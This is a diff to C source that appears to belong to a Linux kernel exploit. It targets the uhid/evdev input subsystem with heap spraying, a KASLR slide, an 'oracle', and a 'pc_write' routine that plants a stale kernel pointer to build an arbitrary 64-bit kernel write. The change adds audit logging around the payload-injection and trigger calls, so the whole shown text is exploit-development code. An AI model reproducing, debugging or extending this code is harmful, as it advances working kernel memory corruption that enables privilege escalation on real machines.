@@ -2196,8 +2196,16 @@ static int pchain_first(struct pchain *pc, unsigned long long target,
                         (etype == EV_ABS) ? (pc->base + UHID_DATA_OFF + C_OFF_SCRATCH)
                                           : target,
                         etype, ecode, evalue);
-    if (uhid_input2(pc->a->fd, pl, 1) < 0)
-        goto out;
+    {
+        int irc = uhid_input2(pc->a->fd, pl, 1);
+        PLOG("audit first payload target=%#llx vals=%#llx base=%#llx slide=%#llx "
+             "etype=%u ecode=%#x evalue=%#x pad_fd=%d input2=%d\n",
+             target,
+             (unsigned long long)((etype == EV_ABS) ? (pc->base + UHID_DATA_OFF + C_OFF_SCRATCH) : target),
+             pc->base, pc->slide, etype, ecode, evalue, pc->pad_fd, irc);
+        if (irc < 0)
+            goto out;
+    }
     usleep(20000);
     unsigned long long touch_dev = 0;
     unsigned long long cand[3] = { 0, 0, 0 };
@@ -2601,12 +2609,17 @@ static int pchain_first(struct pchain *pc, unsigned long long target,
          * its own refires if the first trigger did not land. */
         unsigned char rep[2] = { 0x02, 0x02 };
         for (int r = 0; r < (int)g_prof.spray_trigger_rounds; r++) {
-            (void)uhid_input_raw(pc->pad_fd, rep, sizeof(rep));
+            int prc = uhid_input_raw(pc->pad_fd, rep, sizeof(rep));
+            PLOG("audit first trigger r=%d pad_fd=%d rc=%d touch=%#llx "
+                 "oracle_live=%d\n",
+                 r, pc->pad_fd, prc, pc->touch_dev, pc->oracle_live);
             usleep(25000);
         }
     }
     usleep(100000);
     pc->started = 1;
+    PLOG("audit first done target=%#llx touch=%#llx oracle_live=%d\n",
+         target, pc->touch_dev, pc->oracle_live);
     rc = 0;
 out:
     evdev_watch_close(&ecw);
@@ -2645,8 +2658,18 @@ static int pchain_re(struct pchain *pc, unsigned long long target,
                         (etype == EV_ABS) ? (pc->base + UHID_DATA_OFF + C_OFF_SCRATCH)
                                           : target,
                         etype, ecode, evalue);
-    if (uhid_input2(pc->a->fd, pl, 1) < 0)
-        goto out;
+    {
+        int irc = uhid_input2(pc->a->fd, pl, 1);
+        PLOG("audit re payload target=%#llx vals=%#llx base=%#llx slide=%#llx "
+             "etype=%u ecode=%#x evalue=%#x pad_fd=%d input2=%d "
+             "oracle_live=%d touch=%#llx\n",
+             target,
+             (unsigned long long)((etype == EV_ABS) ? (pc->base + UHID_DATA_OFF + C_OFF_SCRATCH) : target),
+             pc->base, pc->slide, etype, ecode, evalue, pc->pad_fd, irc,
+             pc->oracle_live, pc->touch_dev);
+        if (irc < 0)
+            goto out;
+    }
     usleep(1000);
     /* Clear the ring while the old skb still occupies the slot, so the
      * post-drain window before the spray stays as short as possible. */
@@ -2686,17 +2709,20 @@ static int pchain_re(struct pchain *pc, unsigned long long target,
                  target, total);
             goto out;
         }
-        PLOG("oracle retrigger t=%#llx depth=%ld\n", target, total);
+        PLOG("oracle retrigger t=%#llx depth=%ld touch=%#llx\n",
+             target, total, pc->touch_dev);
         /* One report can be dropped before it reaches the pad handler;
          * the pre-filled num_vals survives until a pass actually runs,
          * so a few repeats are free once the chain has executed. */
         for (int r = 0; r < 4; r++) {
             int prc = uhid_input_raw(pc->pad_fd, rep, sizeof(rep));
 
-            PLOG("pad trigger r=%d fd=%d rc=%d\n", r, pc->pad_fd, prc);
+            PLOG("audit re trigger r=%d pad_fd=%d rc=%d target=%#llx touch=%#llx\n",
+                 r, pc->pad_fd, prc, target, pc->touch_dev);
             usleep(8000);
         }
         rc = 0;
+        PLOG("audit re done target=%#llx rc=0\n", target);
     } else {
         /* No captured pointer: same interleave as the bootstrap fire, a
          * refire that lands on any round gets its chain walk from that
@@ -2742,16 +2768,25 @@ static int pc_write(struct pchain *pc, unsigned long long target,
     /* outq[0] must look like a stale kernel pointer before the -2 trick can
      * rebuild a full 64-bit target in it.  A drained anchor leaves it NULL,
      * so plant the high half first (bytes 4..7 = base's direct-map window). */
+    PLOG("audit pc_write target=%#llx ecode=%#x evalue=%#x spray_n=%ld "
+         "primed=%d oracle_live=%d touch=%#llx\n",
+         target, ecode, evalue, spray_n, g_outq_primed,
+         pc->oracle_live, pc->touch_dev);
     if (!g_outq_primed) {
         unsigned hi16 = (unsigned)((pc->base >> 32) & 0xffff);
 
         if (pchain_re(pc, pc->base + UHID_OUTQ_OFF + 2, EV_PWR, hi16,
-                      0xffff, spray_n) < 0)
+                      0xffff, spray_n) < 0) {
+            PLOG("audit pc_write prime failed\n");
             return -1;
+        }
         g_outq_primed = 1;
+        PLOG("audit pc_write prime ok high=%#x\n", hi16);
     }
     int rc = pchain_re(pc, target, EV_PWR, ecode, evalue, spray_n);
     spray_drain();
+    PLOG("audit pc_write done target=%#llx rc=%d primed=%d\n",
+         target, rc, g_outq_primed);
     return rc;
 }
 
